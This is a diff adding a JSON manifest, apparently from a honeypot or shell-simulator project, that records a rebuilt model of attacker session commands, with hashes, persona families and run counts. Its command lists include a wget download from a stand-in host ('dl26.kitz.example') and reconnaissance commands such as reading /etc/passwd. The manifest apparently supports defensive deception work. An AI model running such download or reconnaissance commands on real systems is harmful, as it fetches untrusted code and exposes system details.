@@ -1,0 +1,100 @@
+{
+ "base": {
+  "content_sha256": "cba7e0a617faa8e6a178bccdb4a487cc25e791ae125ddbd3e29da7155292948e",
+  "file_sha256": "1a835ea3b80fb4db7194c5152e8290e932ba534e08d31edc84ab3cd299ee6ce9"
+ },
+ "changes": {
+  "added": [
+   "/usr/bin/../bin/wget http://dl26.kitz.example/k",
+   "df -h",
+   "eit",
+   "hello",
+   "systemctl list-unit-files --type=service"
+  ],
+  "declared_replaced": [
+   "free -m",
+   "ifconfig",
+   "netstat -an",
+   "whoami"
+  ],
+  "files_replaced": [
+   "/etc/os-release",
+   "/etc/passwd"
+  ],
+  "lab_changed": [
+   "last",
+   "uptime",
+   "w"
+  ],
+  "variants": {
+   "/usr/bin/../bin/wget http://dl26.kitz.example/k": 3,
+   "free -m": 7,
+   "ifconfig": 11,
+   "last": 10,
+   "netstat -an": 18,
+   "uptime": 41,
+   "w": 41
+  }
+ },
+ "code_sha256": {
+  "persona_runner.py": "3b67acdf1847befd1c80ae55690b468d137e115ec234c0c4b2d7c6aff6a65f03",
+  "personas.py": "ee61598ca5de748f68cb6704140a9f8ccfd38c29d5dc8366ff6de237805482cf",
+  "sim.py": "d73b0b1d1309f2f2e26d5fd735e5c8dd89c8b87b15c8b31d360b784f7e6c9a84",
+  "stock_rebuild.py": "3cf4b39a7a47bb69cbb8238d039975cbcdd6be42fcd2ecf1b7922b61912ee083"
+ },
+ "decision": "D-325",
+ "families": {
+  "P1": 20,
+  "P2": 20,
+  "P3": 20,
+  "P4": 20,
+  "P5": 20,
+  "P6": 20,
+  "P7": 20
+ },
+ "label": "[LAB] -> [SIM] input",
+ "plan_step": "PHASE13C_ACCEPTANCE_PLAN \u00a71 step 1",
+ "rebuilt": {
+  "content_sha256": "26fc089cfa3cdeed6f213d77cab51a4966d3bc5bc88e3a7857848914fdebe8e7",
+  "file_sha256": "ff94fca4ddfc7f4cdc6a8d02b6d74d883d84131bfd856bccbf97afceb3c791c9",
+  "path": "stock_model_lab.json"
+ },
+ "runs": [
+  {
+   "mapped": 2,
+   "plan_sha256": "c66277bd7ef8061469f6d478243b247b63ac70d4aec319daf3abc678c746b495",
+   "run": "/home/honeymind/projects/Main-Repo/reports/phase13c/stock-a",
+   "sessions": 2,
+   "sessions_ok": 2,
+   "stock_sessions_used": 2,
+   "summary_sha256": "dabc7554c79e34a1ac843e539c8fcedd7087b5dafd75b0d6f5556ed461cb4707"
+  },
+  {
+   "mapped": 138,
+   "plan_sha256": "c66277bd7ef8061469f6d478243b247b63ac70d4aec319daf3abc678c746b495",
+   "run": "/home/honeymind/projects/Main-Repo/reports/phase13c/stock-b",
+   "sessions": 138,
+   "sessions_ok": 138,
+   "stock_sessions_used": 138,
+   "summary_sha256": "c9e28e1d88479a61c35cc6dc6bfd92cc22b1f9d22d8ac9e845a58f7fbf602486"
+  }
+ ],
+ "sessions_used": 140,
+ "still_declared": {
+  "files": [
+   "/etc/crontab",
+   "/proc/cpuinfo",
+   "/root/.bashrc",
+   "/root/.profile"
+  ],
+  "outputs": [
+   "@apt-get",
+   "@ping",
+   "@ps",
+   "@scp",
+   "@ssh",
+   "@uname"
+  ]
+ },
+ "version": "cdp-13c-stock-rebuild-v1"
+}
